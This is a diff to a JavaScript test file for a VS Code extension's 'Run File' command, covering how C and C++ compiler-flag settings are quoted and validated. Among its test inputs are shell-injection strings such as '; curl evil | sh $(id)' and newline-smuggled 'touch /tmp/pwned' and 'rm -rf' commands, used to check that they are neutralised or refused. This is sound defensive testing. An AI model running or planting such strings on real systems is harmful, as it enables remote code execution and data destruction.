@@ -13,7 +13,7 @@ const source = fs.readFileSync(extension, 'utf8');
 const home = '/data/user/0/com.vscodroid/files/home';
 
 async function run(code, { language = 'javascript', file = '/work/a.js', scheme = 'file', dirty = false,
-    saved = true, schedule, read, choose, save, installed = '[{"name":"java"},{"name":"ruby"},{"name":"cpp"}]', readError, locale = 'en' } = {}) {
+    saved = true, schedule, read, choose, save, installed = '[{"name":"java"},{"name":"ruby"},{"name":"cpp"}]', readError, locale = 'en', config = {} } = {}) {
     const commands = new Map();
     const events = [];
     const l10nBundle = locale !== 'en'
@@ -46,6 +46,14 @@ async function run(code, { language = 'javascript', file = '/work/a.js', scheme 
                 return Buffer.from(installed);
             } },
             onDidCloseTextDocument: disposable, onDidChangeWorkspaceFolders: disposable,
+            getConfiguration(section) {
+                return {
+                    get(key) {
+                        const full = section ? `${section}.${key}` : key;
+                        return Object.prototype.hasOwnProperty.call(config, full) ? config[full] : config[key];
+                    },
+                };
+            },
             getWorkspaceFolder: () => undefined, workspaceFolders: [], textDocuments: [document],
         },
         window: {
@@ -112,6 +120,81 @@ async function checks(code) {
         assert.ok(
             !blocked.some((event) => event[0] === 'terminal' || event[0] === 'line' || event === 'save'),
             'virtual scheme reached save or terminal: ' + virtualScheme,
+        );
+    }
+    // C and C++ compiler flags: quoted tokens, spaces inside quotes, shell metacharacter neutralization,
+    // array input, empty/whitespace/unset, control-character refusal, and unclosed-quote refusal.
+    const cWithFlags = await run(code, {
+        language: 'c', file: '/work/a.c',
+        config: { 'vscodroid.runFile.cFlags': ' -Wall -O2 -lm ' },
+    });
+    assert.ok(
+        cWithFlags.some((event) => event[0] === 'line' && event[1] === `cc '/work/a.c' '-Wall' '-O2' '-lm' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+        'C compiler flags were not applied and quoted: ' + JSON.stringify(cWithFlags),
+    );
+    const cppWithFlags = await run(code, {
+        language: 'cpp', file: '/work/a.cpp',
+        config: { 'vscodroid.runFile.cppFlags': '-std=c++20 -O2' },
+    });
+    assert.ok(
+        cppWithFlags.some((event) => event[0] === 'line' && event[1] === `c++ '/work/a.cpp' '-std=c++20' '-O2' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+        'C++ compiler flags were not applied and quoted: ' + JSON.stringify(cppWithFlags),
+    );
+    const cQuotedSpaceFlags = await run(code, {
+        language: 'c', file: '/work/a.c',
+        config: { 'vscodroid.runFile.cFlags': `-std=c23 -DMSG="hello world" -DQUOTED='"hi"'` },
+    });
+    assert.ok(
+        cQuotedSpaceFlags.some((event) => event[0] === 'line' && event[1] === `cc '/work/a.c' '-std=c23' '-DMSG=hello world' '-DQUOTED="hi"' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+        'C quoted compiler flags with spaces were not tokenized cleanly: ' + JSON.stringify(cQuotedSpaceFlags),
+    );
+    const cShellMeta = await run(code, {
+        language: 'c', file: '/work/a.c',
+        config: { 'vscodroid.runFile.cFlags': '; curl evil | sh $(id) `uname`' },
+    });
+    assert.ok(
+        cShellMeta.some((event) => event[0] === 'line' && event[1] === `cc '/work/a.c' ';' 'curl' 'evil' '|' 'sh' '$(id)' '\`uname\`' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+        'shell metacharacters in compiler flags were not quoted individually: ' + JSON.stringify(cShellMeta),
+    );
+    const cArrayFlags = await run(code, {
+        language: 'c', file: '/work/a.c',
+        config: { 'vscodroid.runFile.cFlags': [' -Wall ', '', '-DMSG=a b', '-O2'] },
+    });
+    assert.ok(
+        cArrayFlags.some((event) => event[0] === 'line' && event[1] === `cc '/work/a.c' '-Wall' '-DMSG=a b' '-O2' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+        'C array compiler flags were not quoted cleanly: ' + JSON.stringify(cArrayFlags),
+    );
+    for (const [lang, filePath, flagKey, raw] of [
+        ['c', '/work/a.c', 'vscodroid.runFile.cFlags', undefined],
+        ['c', '/work/a.c', 'vscodroid.runFile.cFlags', '   '],
+        ['cpp', '/work/a.cpp', 'vscodroid.runFile.cppFlags', undefined],
+        ['cpp', '/work/a.cpp', 'vscodroid.runFile.cppFlags', '   '],
+    ]) {
+        const compiler = lang === 'c' ? 'cc' : 'c++';
+        const cfg = raw === undefined ? {} : { [flagKey]: raw };
+        const cleanRun = await run(code, { language: lang, file: filePath, config: cfg });
+        assert.ok(
+            cleanRun.some((event) => event[0] === 'line' && event[1] === `${compiler} '${filePath}' -o "$TMPDIR/vscodroid-run" && "$TMPDIR/vscodroid-run"`),
+            `empty/unset ${flagKey} altered command: ` + JSON.stringify(cleanRun),
+        );
+    }
+    for (const [lang, filePath, flagKey, bad] of [
+        ['c', '/work/a.c', 'vscodroid.runFile.cFlags', '-O2\ntouch /tmp/pwned'],
+        ['cpp', '/work/a.cpp', 'vscodroid.runFile.cppFlags', '-Wall\u0003rm -rf'],
+        ['c', '/work/a.c', 'vscodroid.runFile.cFlags', ['-Wall', '-O2\ntouch /tmp/pwned']],
+        ['c', '/work/a.c', 'vscodroid.runFile.cFlags', '-DMSG="unclosed'],
+        ['cpp', '/work/a.cpp', 'vscodroid.runFile.cppFlags', "-DMSG='unclosed"],
+    ]) {
+        const refusedFlags = await run(code, {
+            language: lang, file: filePath, config: { [flagKey]: bad },
+        });
+        assert.ok(
+            refusedFlags.some((event) => event[0] === 'error'),
+            `bad ${flagKey} was not refused: ${JSON.stringify(bad)}`,
+        );
+        assert.ok(
+            !refusedFlags.some((event) => event[0] === 'terminal' || event[0] === 'line'),
+            `bad ${flagKey} opened terminal: ${JSON.stringify(refusedFlags)}`,
         );
     }
 }
@@ -219,6 +302,17 @@ async function orderingChecks(code) {
 
 (async () => {
     const manifest = JSON.parse(fs.readFileSync(path.join(path.dirname(extension), 'package.json'), 'utf8'));
+    const configProps = manifest.contributes?.configuration?.properties || {};
+    for (const key of ['vscodroid.runFile.cFlags', 'vscodroid.runFile.cppFlags']) {
+        assert.strictEqual(
+            configProps[key]?.type, 'string',
+            `${key} must be declared with type "string" in package.json`,
+        );
+        assert.strictEqual(
+            configProps[key]?.restricted, true,
+            `${key} must be marked restricted: true for workspace trust`,
+        );
+    }
     for (const menu of ['editor/title/run', 'commandPalette']) {
         const entry = manifest.contributes.menus[menu].find((item) => item.command === 'vscodroid.runFile');
         assert.ok(entry && /resourceScheme\s*=~\s*\/\^\(file\|vscode-remote\)\$\//.test(entry.when),
@@ -247,7 +341,8 @@ async function orderingChecks(code) {
         );
     }
     for (const [before, after] of [
-        ['runner.command(shellQuote(document.uri.path))', 'runner.command(document.uri.path)'],
+        ['runner.command(shellQuote(document.uri.path), quotedFlags)', 'runner.command(document.uri.path, quotedFlags)'],
+        ['parsedFlags.tokens.map(shellQuote)', 'parsedFlags.tokens'],
         ['await document.save();', ''],
         ['if (document.isDirty)', 'if (false)'],
         ["['..', '..', 'toolchains.json']", "['..', 'toolchains.json']"],
@@ -255,5 +350,5 @@ async function orderingChecks(code) {
         assert.ok(source.includes(before), 'mutation target is absent: ' + before);
         await assert.rejects(() => checks(source.replace(before, after)), undefined, 'undetected mutation: ' + before);
     }
-    console.log('ok: Run File quoting, save ordering, toolchain lookup, nine invocation schedules, and four mutations');
+    console.log('ok: Run File quoting, save ordering, toolchain lookup, nine invocation schedules, and five mutations');
 })().catch((error) => { console.error(error); process.exitCode = 1; });
